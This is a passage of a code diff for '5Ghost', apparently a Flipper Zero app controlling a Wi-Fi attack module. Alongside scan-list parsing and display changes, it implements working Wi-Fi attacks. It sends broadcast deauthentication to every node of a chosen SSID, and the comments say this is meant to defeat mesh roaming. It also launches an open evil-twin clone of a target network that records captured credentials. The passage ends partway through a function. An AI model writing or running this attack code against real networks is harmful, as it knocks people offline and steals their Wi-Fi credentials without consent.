+    char buffer[160];
+    char* f[7];
+    int nf = 0;
+    out[0] = '\0';
+    if(len < 4 || len >= sizeof(buffer)) return;
+    memcpy(buffer, line + 3, len - 3);
+    buffer[len - 3] = '\0';
+    f[nf++] = buffer;
+    for(char* c = buffer; *c && nf < 7; c++) {
+        if(*c == '|') {
+            *c = '\0';
+            f[nf++] = c + 1;
+        }
+    }
+    if(nf < 3) return;
+    strncpy(out, f[2], 17);
+    out[17] = '\0';
+}
+
+// First filled HT / country wins. A later round may fill unk or an empty country.
+static void ghost_fill_apx(APDetails* ap, const char* line, size_t len) {
+    char buffer[80];
+    char* f[5];
+    int nf = 0;
+    if(len < 5 || len - 4 >= sizeof(buffer)) return;
+    memcpy(buffer, line + 4, len - 4);
+    buffer[len - 4] = '\0';
+    f[nf++] = buffer;
+    for(char* c = buffer; *c && nf < 5; c++) {
+        if(*c == '|') {
+            *c = '\0';
+            f[nf++] = c + 1;
+        }
+    }
+    if(nf < 4) return;
+    if(ap->ht == 0 && strncmp(f[1], "ht=", 3) == 0) {
+        uint8_t ht = 0;
+        int8_t off = 0;
+        if(strcmp(f[1] + 3, "20") == 0)
+            ht = 20;
+        else if(strcmp(f[1] + 3, "40") == 0)
+            ht = 40;
+        if(strncmp(f[2], "off=", 4) == 0) {
+            const int o = atoi(f[2] + 4);
+            if(o >= 0 && o <= 3) off = (int8_t)o;
+        }
+        if(ht != 0) {
+            ap->ht = ht;
+            ap->off = off;
+        }
+    }
+    if(ap->cc[0] == '\0' && strncmp(f[3], "cc=", 3) == 0) {
+        const char* s = f[3] + 3;
+        int n = 0;
+        while(n < 3 && s[n] >= 0x20 && s[n] < 0x7f) {
+            ap->cc[n] = s[n];
+            n++;
+        }
+        ap->cc[n] = '\0';
+        while(n > 0 && ap->cc[n - 1] == ' ')
+            ap->cc[--n] = '\0';
+    }
+}
+
+// APX idx restarts every sweep. Bind each APX to the AP line in front of it.
+static void ghost_apply_apx_follow(Ghost5App* app, const char* text) {
+    const char* p = text;
+    char last_bssid[18];
+    last_bssid[0] = '\0';
+    if(!p) return;
+    while(*p != '\0') {
+        const char* eol = strchr(p, '\n');
+        size_t len;
+        if(!eol) eol = p + strlen(p);
+        len = (size_t)(eol - p);
+        if(len > 0 && p[len - 1] == '\r') len--;
+        if(len >= 3 && p[0] == 'A' && p[1] == 'P' && p[2] == ':') {
+            ghost_bssid_from_ap_line(p, len, last_bssid);
+        } else if(len >= 4 && p[0] == 'A' && p[1] == 'P' && p[2] == 'X' && p[3] == ':') {
+            APDetails* ap = ghost_find_bssid(app, last_bssid);
+            if(ap) ghost_fill_apx(ap, p, len);
+        }
+        if(*eol == '\0') break;
+        p = eol + 1;
+    }
+}
+
+static void ghost_merge_saved_lines(Ghost5App* app, const FuriString* saved_lines) {
+    const char* text;
+    G5ApMergeRow* rows;
+    APDetails* list;
+    int n = 0;
+    int rc;
+    int i;
+
+    if(!saved_lines) return;
+    text = furi_string_get_cstr(saved_lines);
+    rows = malloc(sizeof(G5ApMergeRow) * G5_AP_MERGE_MAX);
+    if(!rows) return;
+    rc = g5_ap_merge(text, rows, G5_AP_MERGE_MAX, &n);
+    if(rc != G5_AP_MERGE_OK || n <= 0) {
+        free(rows);
+        return;
+    }
+    list = malloc(sizeof(APDetails) * (size_t)n);
+    if(!list) {
+        free(rows);
+        return;
+    }
+    for(i = 0; i < n; i++) {
+        list[i].APssid = malloc(strlen(rows[i].ssid) + 1);
+        if(!list[i].APssid) {
+            for(int k = 0; k < i; k++)
+                free(list[k].APssid);
+            free(list);
+            free(rows);
+            return;
+        }
+        strcpy(list[i].APssid, rows[i].ssid);
+        list[i].idAP = rows[i].idx;
+        strncpy(list[i].APbssid, rows[i].bssid, 17);
+        list[i].APbssid[17] = '\0';
+        list[i].channel = rows[i].channel;
+        list[i].security = rows[i].security;
+        list[i].rssi = rows[i].rssi;
+        list[i].pmf = rows[i].pmf;
+        list[i].deauth = false;
+        list[i].selected = false;
+        list[i].ht = 0;
+        list[i].off = 0;
+        list[i].cc[0] = '\0';
+    }
+    free(rows);
+    for(i = 0; i < app->wifiCount; i++)
+        free(app->wifiList[i].APssid);
+    free(app->wifiList);
+    app->wifiList = list;
+    app->wifiCount = n;
+    ghost_apply_apx_follow(app, text);
+}
+
+// Merge only after SCAN:OK. Detach ap_lines under ap_lines_mutex so UART worker cannot UAF it.
+static void ghost_listap_finish_rows(Ghost5App* app) {
+    bool was_defer = false;
+    FuriString* saved = NULL;
+    if(app->ap_lines_mutex &&
+       furi_mutex_acquire(app->ap_lines_mutex, FuriWaitForever) == FuriStatusOk) {
+        was_defer = app->listap_defer;
+        app->listap_defer = false;
+        saved = app->ap_lines;
+        app->ap_lines = NULL;
+        furi_mutex_release(app->ap_lines_mutex);
+    } else {
+        app->listap_defer = false;
+    }
+    if(was_defer && scanFinish && saved) ghost_merge_saved_lines(app, saved);
+    if(saved) furi_string_free(saved);
+}
+
+void scan_networks_scene_on_enter(void* context) {
     Ghost5App* app = context;
     app->menuIndex = 0;
     ghost_wifi_sweep_begin(app);
@@ -1909,17 +2644,18 @@ void scan_networks_scene_on_enter(void* context) {
     view_dispatcher_switch_to_view(app->view_dispatcher, loadingView);
     // 5Ghost P4/P5: LISTAP (passive beacon sweep) replaces the active SCAN, which returns
     // zero APs on Ameba 3.1.7. LISTAP streams the AP: rows and a final SCAN:OK itself, so the
-    // old separate LIST request is gone. Sweep is 38 channels x 280ms (~10.6s) -> wait up to 50.
-    uart_helper_send(app->uart_helper, "LISTAP\n", 7);
+    // old separate LIST request is gone. One sweep is 38 channels x 280ms (~10.6s).
     scanFinish = false;
+    ghost_listap_begin(app);
     int times = 0;
-    while(scanFinish == false && times < 50) {
-        notification_message(app->notif, &seq_scan_pulse); // 5Ghost task8: dim-blue scanning pulse
+    const int wait_ticks = ghost_listap_wait_ticks(app);
+    while(scanFinish == false && times < wait_ticks) {
+        ghost_flipper_led_scan_pulse(app); // 5Ghost task8 / RGB-06: gated dim-blue scanning pulse
         furi_delay_ms(500);
         times++;
     }
-    notification_message(
-        app->notif, &sequence_reset_blue); // 5Ghost task8: LED off when sweep ends
+    ghost_flipper_led_reset(app); // 5Ghost task8 / RGB-06: LED off when sweep ends
+    ghost_listap_finish_rows(app);
     // 5Ghost task26: if SCAN:OK never came back the module isn't responding. Record it so
     // List Wifis can show timeout copy instead of a silent empty list. Not a 5V sensor.
     app->scan_timed_out = (scanFinish == false);
@@ -1929,7 +2665,6 @@ void scan_networks_scene_on_enter(void* context) {
     scene_manager_next_scene(app->scene_manager, listNetworksScene);
 }
 bool scan_networks_scene_on_event(void* context, SceneManagerEvent event) {
-    FURI_LOG_D(TAG, __func__);
     UNUSED(context);
     switch(event.type) {
     case SceneManagerEventTypeCustom:
@@ -1940,7 +2675,6 @@ bool scan_networks_scene_on_event(void* context, SceneManagerEvent event) {
     return false;
 }
 void scan_networks_scene_on_exit(void* context) {
-    FURI_LOG_D(TAG, __func__);
     UNUSED(context);
 }
 // 5Ghost P8 UI redesign: rich-row scan list. Each row = [lock] SSID [band] [signal],
@@ -2051,10 +2785,12 @@ static void ghost_uart_empty_copy(
     const char* empty_sub,
     const char** main_out,
     const char** sub_out) {
+    G5IdentInfo ident;
+    fw_ident_snapshot(app, &ident);
     if(app && app->uart_port_busy) {
         *main_out = "USART busy";
         *sub_out = "Listen UART=None";
-    } else if(app && timed_out && app->fw_status == FwNoModule) {
+    } else if(app && timed_out && ident.status == G5_FW_NO_MODULE) {
         *main_out = "No UART reply";
         *sub_out = "OK=retry";
     } else if(app && timed_out) {
@@ -2076,19 +2812,29 @@ static void ghost_list_draw_callback(Canvas* canvas, void* model) {
         // Wi-Fi list only. STA still uses ghost_uart_empty_copy and its "OK=retry" line.
         const char* main_s = "No APs found";
         const char* sub_s = "Right: scan";
+        G5IdentInfo ident;
+        fw_ident_snapshot(app, &ident);
         if(app && app->uart_port_busy) {
             main_s = "USART busy";
             sub_s = "Listen UART=None";
-        } else if(app && app->scan_timed_out && app->fw_status == FwNoModule) {
+        } else if(app && app->scan_timed_out && ident.status == G5_FW_NO_MODULE) {
             main_s = "No UART reply";
         } else if(app && app->scan_timed_out) {
             main_s = "No response";
         }
         ghost_ui_header(canvas, "Scan", NULL);
-        canvas_set_font(canvas, FontPrimary);
-        canvas_draw_str_aligned(canvas, 64, 32, AlignCenter, AlignCenter, main_s);
-        canvas_set_font(canvas, FontSecondary);
-        canvas_draw_str_aligned(canvas, 64, 46, AlignCenter, AlignCenter, sub_s);
+        if(app && app->scan_save_failed) {
+            canvas_set_font(canvas, FontPrimary);
+            canvas_draw_str_aligned(canvas, 64, 28, AlignCenter, AlignCenter, main_s);
+            canvas_set_font(canvas, FontSecondary);
+            canvas_draw_str_aligned(canvas, 64, 44, AlignCenter, AlignCenter, "Save failed");
+            canvas_draw_str_aligned(canvas, 64, 56, AlignCenter, AlignCenter, sub_s);
+        } else {
+            canvas_set_font(canvas, FontPrimary);
+            canvas_draw_str_aligned(canvas, 64, 32, AlignCenter, AlignCenter, main_s);
+            canvas_set_font(canvas, FontSecondary);
+            canvas_draw_str_aligned(canvas, 64, 46, AlignCenter, AlignCenter, sub_s);
+        }
         return;
     }
 
@@ -2111,6 +2857,12 @@ static void ghost_list_draw_callback(Canvas* canvas, void* model) {
         // hit and that Back stops it (handled in the input callback).
         snprintf(title, sizeof(title), "Deauth: %d AP", nrun);
         strncpy(hint, "Back=stop", sizeof(hint) - 1);
+        hint[sizeof(hint) - 1] = '\0';
+    } else if(app->scan_save_failed) {
+        // Short title so "Save failed" stays on the header and does not cover the rows.
+        strncpy(title, "Scan", sizeof(title) - 1);
+        title[sizeof(title) - 1] = '\0';
+        strncpy(hint, "Save failed", sizeof(hint) - 1);
         hint[sizeof(hint) - 1] = '\0';
     } else {
         snprintf(title, sizeof(title), "Scan: %d APs", app->wifiCount);
@@ -2169,6 +2921,10 @@ static void ghost_list_draw_callback(Canvas* canvas, void* model) {
                 }
             }
             if(same > 1) snprintf(tag, sizeof(tag), " (%d)", idx);
+        }
+        if(g5_ch_cap(ap->channel) == G5ChDfsRestricted) {
+            size_t len = strlen(tag);
+            if(len + 4 < sizeof(tag)) snprintf(tag + len, sizeof(tag) - len, " DFS");
         }
         int tag_w = tag[0] ? canvas_string_width(canvas, tag) : 0;
         int full_w = canvas_string_width(canvas, name);
@@ -2361,11 +3117,13 @@ static void multi_deauth_start(Ghost5App* app) {
     furi_delay_ms(30);
     int added = 0;
     int skipped_dfs = 0;
+    int skipped_ch = 0;
     for(int i = 0; i < app->wifiCount && added < GHOST_MULTI_DEAUTH_MAX; i++) {
         if(!app->wifiList[i].selected) continue;
         if(!g5_tx_ch(app->wifiList[i].channel)) {
             skipped_dfs++;
-            continue; // DFS: RX only — do not send DEAUTHADD
+            if(skipped_ch == 0) skipped_ch = app->wifiList[i].channel;
+            continue; // DFS / unknown: do not send DEAUTHADD
         }
         // strip colons from "AA:BB:CC:DD:EE:FF" -> 12 hex (feeds DEAUTHADD's <bssid> token)
         char bssid12[13];
@@ -2382,7 +3140,7 @@ static void multi_deauth_start(Ghost5App* app) {
         furi_delay_ms(30); // pace so the module's slow line reader drains each command
     }
     if(added == 0) {
-        if(skipped_dfs > 0) g5_show_rx_only(app);
+        if(skipped_dfs > 0) g5_show_ch_block(app, skipped_ch);
         return;
     }
     uart_helper_send(app->uart_helper, "DEAUTHRUN\n", 10); // arm the accumulated round-robin
@@ -2392,7 +3150,6 @@ static void multi_deauth_start(Ghost5App* app) {
 }
 
 void list_networks_scene_on_enter(void* context) {
-    FURI_LOG_D(TAG, __func__);
     Ghost5App* app = context;
     app->menuIndex = 1;
     // 5Ghost 阶段1: order strongest-signal-first before the CSV export and the view
@@ -2402,9 +3159,9 @@ void list_networks_scene_on_enter(void* context) {
     if(app->wifiCount > 1) {
         wifi_sort_list(app->wifiList, app->wifiCount);
     }
-    // 5Ghost task9: auto-export this scan to SD once (reset on each fresh SCAN).
-    if(app->wifiCount > 0 && !app->scan_exported) {
-        ghost_export_scan_csv(app);
+    // Finished sweep only. Timeout leaves the list empty and does not write a directory.
+    if(app->wifi_sweep_done && !app->scan_exported) {
+        ghost_save_scan_session(app);
     }
     with_view_model(
         app->list_view,
@@ -2424,7 +3181,6 @@ void list_networks_scene_on_enter(void* context) {
     ghost_ssid_timer_start(app);
 }
 bool list_networks_scene_on_event(void* context, SceneManagerEvent event) {
-    FURI_LOG_D(TAG, __func__);
     Ghost5App* app = context;
     if(event.type == SceneManagerEventTypeBack) {
         // Skip the scan scene under this list. previous_scene would re-enter it and LISTAP again.
@@ -2449,7 +3205,6 @@ bool list_networks_scene_on_event(void* context, SceneManagerEvent event) {
     return false;
 }
 void list_networks_scene_on_exit(void* context) {
-    FURI_LOG_D(TAG, __func__);
     Ghost5App* app = context;
     ghost_ssid_timer_stop(app);
     // MULTI-AP C2: never leave the scene with a multi-deauth still running in the firmware.
@@ -2467,13 +3222,11 @@ void list_networks_scene_on_exit(void* context) {
 }
 
 void beacon_networks_text_input_callback(void* context) {
-    FURI_LOG_D(TAG, __func__);
     Ghost5App* app = context;
 
     scene_manager_handle_custom_event(app->scene_manager, SsidAPInputSceneSaveEvent);
 }
 static void listed_beacon_items_callback(void* context, uint32_t index) {
-    FURI_LOG_D(TAG, __func__);
     Ghost5App* app = context;
     app->submenuIndex = index;
     switch(index) {
@@ -2499,7 +3252,6 @@ static void listed_beacon_items_callback(void* context, uint32_t index) {
     UNUSED(index);
 }
 void beacon_network_scene_on_enter(void* context) {
-    FURI_LOG_D(TAG, __func__);
     Ghost5App* app = context;
     app->menuIndex = 2;
     submenu_reset(app->submenu);
@@ -2518,61 +3270,69 @@ bool beacon_network_scene_on_event(void* context, SceneManagerEvent event) {
 }
 
 void beacon_network_scene_on_exit(void* context) {
-    FURI_LOG_D(TAG, __func__);
     UNUSED(context);
 }
 void info_wifi_scene_on_enter(void* context);
+static int g5_detail_deauth_launch(Ghost5App* app) {
+    if(!app || !app->wifiList || app->selectedWifi < 0 || app->selectedWifi >= app->wifiCount) {
+        return 0;
+    }
+    // 5Ghost: Deauth ALL APs sharing this SSID. A Mesh network broadcasts the same
+    // name on multiple BSSIDs (different nodes/bands); deauthing only the selected BSSID
+    // misses the node the client roamed to, so it looks like the attack "does nothing".
+    // Accumulate the whole same-SSID group into the firmware's DEAUTHADD target array, then
+    // DEAUTHRUN once so the service loop round-robins every node (MULTI-AP Card C1).
+    const char* target_ssid = app->wifiList[app->selectedWifi].APssid;
+    bool ssid_empty = (target_ssid == NULL || target_ssid[0] == '\0');
+    // Clear any stale firmware target array first, then accumulate. Card A's STOP now
+    // clears unconditionally (even when the radio is already IDLE), so this reliably
+    // starts from an empty array rather than appending onto leftovers.
+    uart_helper_send(app->uart_helper, "STOP\n", 5);
+    int added = 0;
+    // Accumulate protocol: DEAUTHADD <bssid12hex> <client12hex> <ch> per node; client =
+    // broadcast FFFFFFFFFFFF deauths every station of that BSSID. The firmware caps the
+    // array at G5_DEAUTH_MAX (8) and refuses extras (ERR:DEAUTHADD:full) without harm —
+    // a mesh rarely broadcasts one name on more than 8 BSSIDs.
+    for(int i = 0; i < app->wifiCount; i++) {
+        bool same = ssid_empty ? (i == app->selectedWifi) :
+                                 (app->wifiList[i].APssid != NULL &&
+                                  strcmp(app->wifiList[i].APssid, target_ssid) == 0);
+        if(!same) continue;
+        if(!g5_tx_ch(app->wifiList[i].channel)) continue; // DFS sibling: no DEAUTHADD
+        app->wifiList[i].deauth = true;
+        char bssid12[13]; // strip colons from "AA:BB:CC:DD:EE:FF" -> 12 hex
+        int n = 0;
+        for(const char* p = app->wifiList[i].APbssid; *p && n < 12; p++)
+            if(*p != ':') bssid12[n++] = *p;
+        bssid12[n] = '\0';
+        char cmd[44]; // "DEAUTHADD " + 12 + ' ' + 12 + ' ' + up-to-3-digit ch + "\n" + NUL = 41
+        snprintf(
+            cmd, sizeof(cmd), "DEAUTHADD %s FFFFFFFFFFFF %d\n", bssid12, app->wifiList[i].channel);
+        uart_helper_send(app->uart_helper, cmd, strlen(cmd));
+        added++;
+    }
+    if(added > 0) {
+        uart_helper_send(app->uart_helper, "DEAUTHRUN\n", 10); // arm the accumulated round-robin
+    }
+    return added;
+}
+
 void info_wifi_button_press(GuiButtonType result, InputType type, void* context) {
-    FURI_LOG_D(TAG, __func__);
-    FURI_LOG_D(TAG, "%d %d", type, result);
     Ghost5App* app = context;
     if(result == GuiButtonTypeCenter && type == 0) {
-        // 5Ghost: Deauth/Stop ALL APs sharing this SSID. A Mesh network broadcasts the same
-        // name on multiple BSSIDs (different nodes/bands); deauthing only the selected BSSID
-        // misses the node the client roamed to, so it looks like the attack "does nothing".
-        // Accumulate the whole same-SSID group into the firmware's DEAUTHADD target array, then
-        // DEAUTHRUN once so the service loop round-robins every node (MULTI-AP Card C1).
-        // (The old path sent one DEAUTH per node — each is a single-target reset that overwrites
-        // the previous, so only the LAST BSSID was ever actually deauthed; the "deauth_wifis"
-        // multi-target list it claimed to write never existed in the firmware.)
-        const char* target_ssid = app->wifiList[app->selectedWifi].APssid;
-        bool ssid_empty = (target_ssid == NULL || target_ssid[0] == '\0');
-        bool starting = (app->wifiList[app->selectedWifi].deauth == false);
+        if(!app->wifiList || app->selectedWifi < 0 || app->selectedWifi >= app->wifiCount) {
+            return;
+        }
+        APDetails* ap = &app->wifiList[app->selectedWifi];
+        bool starting = (ap->deauth == false);
         if(starting) {
-            if(!g5_tx_ch(app->wifiList[app->selectedWifi].channel)) {
-                g5_show_rx_only(app);
+            if(!g5_tx_ch(ap->channel)) {
+                g5_show_ch_block(app, ap->channel);
                 return;
             }
-            // Clear any stale firmware target array first, then accumulate. Card A's STOP now
-            // clears unconditionally (even when the radio is already IDLE), so this reliably
-            // starts from an empty array rather than appending onto leftovers.
-            uart_helper_send(app->uart_helper, "STOP\n", 5);
-            // Accumulate protocol: DEAUTHADD <bssid12hex> <client12hex> <ch> per node; client =
-            // broadcast FFFFFFFFFFFF deauths every station of that BSSID. The firmware caps the
-            // array at G5_DEAUTH_MAX (8) and refuses extras (ERR:DEAUTHADD:full) without harm —
-            // a mesh rarely broadcasts one name on more than 8 BSSIDs.
-            for(int i = 0; i < app->wifiCount; i++) {
-                bool same = ssid_empty ? (i == app->selectedWifi) :
-                                         (strcmp(app->wifiList[i].APssid, target_ssid) == 0);
-                if(!same) continue;
-                if(!g5_tx_ch(app->wifiList[i].channel)) continue; // DFS sibling: RX only
-                app->wifiList[i].deauth = true;
-                char bssid12[13]; // strip colons from "AA:BB:CC:DD:EE:FF" -> 12 hex
-                int n = 0;
-                for(const char* p = app->wifiList[i].APbssid; *p && n < 12; p++)
-                    if(*p != ':') bssid12[n++] = *p;
-                bssid12[n] = '\0';
-                char cmd[44]; // "DEAUTHADD " + 12 + ' ' + 12 + ' ' + up-to-3-digit ch + "\n" + NUL = 41
-                snprintf(
-                    cmd,
-                    sizeof(cmd),
-                    "DEAUTHADD %s FFFFFFFFFFFF %d\n",
-                    bssid12,
-                    app->wifiList[i].channel);
-                uart_helper_send(app->uart_helper, cmd, strlen(cmd));
-            }
-            uart_helper_send(
-                app->uart_helper, "DEAUTHRUN\n", 10); // arm the accumulated round-robin
+            app->info_skip_sync = true;
+            scene_manager_next_scene(app->scene_manager, deauthConfirmScene);
+            return;
         } else {
             // Firmware STOP is global (back to IDLE, stops all attack); selective
             // per-AP stop is deferred to P5. Clear every deauth flag so the UI matches.
@@ -2607,8 +3367,10 @@ void info_wifi_button_press(GuiButtonType result, InputType type, void* context)
         // target degrades to ch 6 so the twin still comes up rather than silently failing.
         int clone_ch = tgt->channel;
         if(clone_ch < 1 || clone_ch > 13) clone_ch = 6;
+        app->evil_target_ch = tgt->channel;
+        app->evil_actual_ch = clone_ch;
 
-        credentials[0] = '\0';
+        ghost_creds_clear(app);
         app->creds_path[0] = '\0'; // start a new creds file for this capture session
 
         // Firmware setter chain, same cadence as Create AP (one line per tick, 200 ms apart so
@@ -2634,7 +3396,6 @@ void info_wifi_button_press(GuiButtonType result, InputType type, void* context)
         uart_helper_send(app->uart_helper, apcmd, strlen(apcmd));
         furi_delay_ms(200);
         snprintf(apcmd, sizeof(apcmd), "APSTART %s\n", tgt->APssid);
-        FURI_LOG_D(TAG, "clone evil twin: %s ch=%d (own MAC, open)", tgt->APssid, clone_ch);
         uart_helper_send(app->uart_helper, apcmd, strlen(apcmd));
         scene_manager_next_scene(app->scene_manager, evilCredsScene);
     }
@@ -2642,6 +3403,15 @@ void info_wifi_button_press(GuiButtonType result, InputType type, void* context)
 // 5Ghost P8 UI redesign: AP detail card. Big SSID + band chip, lock + full security
 // + inverted PMF! chip (deauth-immune warning), channel + signal bars + RSSI, MAC, and
 // an Edit / Deauth / Evil button row. Own Canvas View (no longer shares app->widget).
+
+// HT20 / HT40+ / HT40- , or "" for unk and for ht=40 with no side.
+static const char* ghost_ap_ht_label(const APDetails* ap) {
+    if(ap->ht == 20) return "HT20";
+    if(ap->ht == 40 && ap->off == 1) return "HT40+";
+    if(ap->ht == 40 && ap->off == 3) return "HT40-";
+    return "";
+}
+
 static void ghost_info_draw_callback(Canvas* canvas, void* model) {
     InfoModel* m = model;
     Ghost5App* app = m->app;
@@ -2699,27 +3469,57 @@ static void ghost_info_draw_callback(Canvas* canvas, void* model) {
         sec[strlen(sec) - 1] = '\0';
     canvas_draw_str(canvas, 14, 24, sec);
 
-    // line 2: channel + band (spelled out) on the left, RSSI right-aligned
-    char cb[28]; // "Ch %d   %s" — headroom for an 11-char int + " 2.4 GHz"
-    snprintf(cb, sizeof(cb), "Ch %d   %s", ap->channel, ghost_ui_band(ap->channel));
-    canvas_draw_str(canvas, 4, 37, cb);
-    char rs[20]; // headroom for "%d dBm"
-    snprintf(rs, sizeof(rs), "%d dBm", ap->rssi);
+    // line 2: channel on the left, RSSI right-aligned. A known HT label takes
+    // the band word's place because both do not fit beside "-100 RSSI". DFS
+    // stays in the string. unk, or a label that still collides, keeps the old
+    // band / DFS text. No APX leaves this line unchanged.
+    char rs[20]; // headroom for "%d RSSI"
+    snprintf(rs, sizeof(rs), "%d RSSI", ap->rssi);
     int rw = canvas_string_width(canvas, rs);
+    const char* ht_label = ghost_ap_ht_label(ap);
+    char cb[40];
+    const G5ChCap ch_cap = g5_ch_cap(ap->channel);
+    if(ch_cap == G5ChDfsRestricted && ht_label[0])
+        snprintf(cb, sizeof(cb), "Ch %d DFS %s", ap->channel, ht_label);
+    else if(ch_cap == G5ChDfsRestricted)
+        snprintf(cb, sizeof(cb), "Ch %d DFS", ap->channel);
+    else if((ch_cap == G5ChActiveTx || ch_cap == G5ChActiveTxUnscoped) && ht_label[0])
+        snprintf(cb, sizeof(cb), "Ch %d %s", ap->channel, ht_label);
+    else if(ch_cap == G5ChActiveTx || ch_cap == G5ChActiveTxUnscoped)
+        snprintf(cb, sizeof(cb), "Ch %d   %s", ap->channel, ghost_ui_band(ap->channel));
+    else if(ht_label[0])
+        snprintf(cb, sizeof(cb), "Ch %d ? %s", ap->channel, ht_label);
+    else
+        snprintf(cb, sizeof(cb), "Ch %d ?", ap->channel);
+    // 122 px is x=4 through x=126. Drop HT rather than paint over RSSI.
+    if(ht_label[0] && canvas_string_width(canvas, cb) + rw + 2 > 122) {
+        if(ch_cap == G5ChDfsRestricted)
+            snprintf(cb, sizeof(cb), "Ch %d DFS", ap->channel);
+        else if(ch_cap == G5ChActiveTx || ch_cap == G5ChActiveTxUnscoped)
+            snprintf(cb, sizeof(cb), "Ch %d   %s", ap->channel, ghost_ui_band(ap->channel));
+        else
+            snprintf(cb, sizeof(cb), "Ch %d ?", ap->channel);
+    }
+    canvas_draw_str(canvas, 4, 37, cb);
     canvas_draw_str(canvas, 126 - rw, 37, rs);
 
-    // line 3: MAC (left) + router vendor from the OUI (right-aligned, only when the
-    // BSSID's first 3 bytes match a known maker — FUNC-D). Unknown OUIs show nothing:
-    // the full MAC above already carries the OUI. Same left/right split as line 2.
+    // line 3: MAC on the left. Country, when present, takes the right slot and
+    // does not add a row. An empty cc leaves that slot to the OUI vendor, same
+    // as before. A vendor that would collide with the MAC or the country is skipped.
     canvas_draw_str(canvas, 4, 49, ap->APbssid);
+    int mac_w = canvas_string_width(canvas, ap->APbssid);
+    int right_edge = 126;
+    if(ap->cc[0]) {
+        int cw = canvas_string_width(canvas, ap->cc);
+        if(126 - cw > 4 + mac_w + 4) {
+            canvas_draw_str(canvas, 126 - cw, 49, ap->cc);
+            right_edge = 126 - cw - 4;
+        }
+    }
     const char* oui_vend = wifi_oui_vendor(ap->APbssid);
     if(oui_vend) {
-        // right-align the vendor, but only if it clears the fixed-width MAC on the
-        // left with a small gap — otherwise skip it rather than overprint. The MAC
-        // is 17 chars; this guard only bites for the widest names (Ubiquiti/MikroTik).
-        int mac_w = canvas_string_width(canvas, ap->APbssid);
         int vw = canvas_string_width(canvas, oui_vend);
-        if(126 - vw > 4 + mac_w + 4) canvas_draw_str(canvas, 126 - vw, 49, oui_vend);
+        if(right_edge - vw > 4 + mac_w + 4) canvas_draw_str(canvas, right_edge - vw, 49, oui_vend);
     }
 
     // action row: a thin rule + three plain labels (Edit | Deauth | Evil), mapped to
@@ -2727,10 +3527,13 @@ static void ghost_info_draw_callback(Canvas* canvas, void* model) {
     if(ap->APssid && strcmp(ap->APssid, "<empty>") != 0) {
         // standard Flipper button affordance — proper left/OK/right key glyphs
         elements_button_left(canvas, "Edit");
-        if(!g5_tx_ch(ap->channel))
-            elements_button_center(canvas, "RX only");
-        else
-            elements_button_center(canvas, ap->deauth ? "Stop" : "Deauth");
+        {
+            const char* block = g5_ch_block_button(g5_ch_cap(ap->channel));
+            if(block)
+                elements_button_center(canvas, block);
+            else
+                elements_button_center(canvas, ap->deauth ? "Stop" : "Deauth");
+        }
         elements_button_right(canvas, "Evil");
     }
 }
@@ -2761,7 +3564,6 @@ static bool ghost_info_input_callback(InputEvent* event, void* context) {
 }
 
 void info_wifi_scene_on_enter(void* context) {
-    FURI_LOG_D(TAG, __func__);
     Ghost5App* app = context;
     with_view_model(
         app->info_view,
@@ -2772,6 +3574,21 @@ void info_wifi_scene_on_enter(void* context) {
         },
         true);
     view_dispatcher_switch_to_view(app->view_dispatcher, wifiInfoView);
+
+    if(app->info_skip_sync) {
+        app->info_skip_sync = false;
+        ghost_ssid_timer_start(app);
+        return;
+    }
+
+    G5IdentInfo ident;
+    fw_ident_snapshot(app, &ident);
+    if(ident.status != G5_FW_OFFICIAL) {
+        // Unofficial / auth=N hardware is scan-only; skip write-side APMAC/REASON/PORTAL
+        // commands so viewing an AP detail card never triggers ERR:AUTH popups.
+        ghost_ssid_timer_start(app);
+        return;
+    }
 
     // push the current attack params to the firmware (unchanged from the widget version)
     char cmd[26] = "";
@@ -2788,7 +3605,6 @@ void info_wifi_scene_on_enter(void* context) {
     ghost_ssid_timer_start(app);
 }
 bool info_wifi_scene_on_event(void* context, SceneManagerEvent event) {
-    FURI_LOG_D(TAG, __func__);
     Ghost5App* app = context;
     if(event.type == SceneManagerEventTypeCustom && event.event == GHOST_EVT_SSID_TICK) {
         with_view_model(
@@ -2801,13 +3617,92 @@ bool info_wifi_scene_on_event(void* context, SceneManagerEvent event) {
     return false;
 }
 void info_wifi_scene_on_exit(void* context) {
-    FURI_LOG_D(TAG, __func__);
     ghost_ssid_timer_stop(context);
+}
+
+static void deauth_confirm_button_cb(GuiButtonType result, InputType type, void* context) {
+    Ghost5App* app = context;
+    if(type != InputTypeShort) return;
+    if(result == GuiButtonTypeLeft) {
+        view_dispatcher_send_custom_event(app->view_dispatcher, GHOST_EVT_DEAUTH_CANCEL);
+    } else if(result == GuiButtonTypeRight) {
+        view_dispatcher_send_custom_event(app->view_dispatcher, GHOST_EVT_DEAUTH_CONFIRM);
+    }
+}
+
+void deauth_confirm_scene_on_enter(void* context) {
+    Ghost5App* app = context;
+    widget_reset(app->widget);
+    widget_add_string_element(app->widget, 64, 2, AlignCenter, AlignTop, FontPrimary, "TX Review");
+    if(app->wifiList && app->selectedWifi >= 0 && app->selectedWifi < app->wifiCount) {
+        const APDetails* ap = &app->wifiList[app->selectedWifi];
+        char ch_line[32];
+        char act_line[32];
+        g5_format_deauth_review_ch(ap->channel, ch_line, sizeof(ch_line));
+        g5_format_deauth_review_action(ap->security, ap->pmf, act_line, sizeof(act_line));
+        widget_add_string_element(
+            app->widget, 64, 15, AlignCenter, AlignTop, FontSecondary, ap->APbssid);
+        widget_add_string_element(
+            app->widget, 64, 26, AlignCenter, AlignTop, FontSecondary, ch_line);
+        widget_add_string_element(
+            app->widget, 64, 37, AlignCenter, AlignTop, FontSecondary, act_line);
+        widget_add_button_element(
+            app->widget, GuiButtonTypeRight, "Send", deauth_confirm_button_cb, app);
+    }
+    widget_add_button_element(
+        app->widget, GuiButtonTypeLeft, "Cancel", deauth_confirm_button_cb, app);
+    view_dispatcher_switch_to_view(app->view_dispatcher, beaconInfoView);
+}
+
+bool deauth_confirm_scene_on_event(void* context, SceneManagerEvent event) {
+    Ghost5App* app = context;
+    if(event.type != SceneManagerEventTypeCustom) return false;
+    if(event.event == GHOST_EVT_DEAUTH_CANCEL) {
+        app->info_skip_sync = true;
+        scene_manager_previous_scene(app->scene_manager);
+        return true;
+    }
+    if(event.event == GHOST_EVT_DEAUTH_CONFIRM) {
+        if(!app->wifiList || app->selectedWifi < 0 || app->selectedWifi >= app->wifiCount) {
+            app->info_skip_sync = true;
+            scene_manager_previous_scene(app->scene_manager);
+            return true;
+        }
+        const APDetails* ap = &app->wifiList[app->selectedWifi];
+        if(!g5_tx_ch(ap->channel)) {
+            int ch = ap->channel;
+            app->info_skip_sync = true;
+            scene_manager_previous_scene(app->scene_manager);
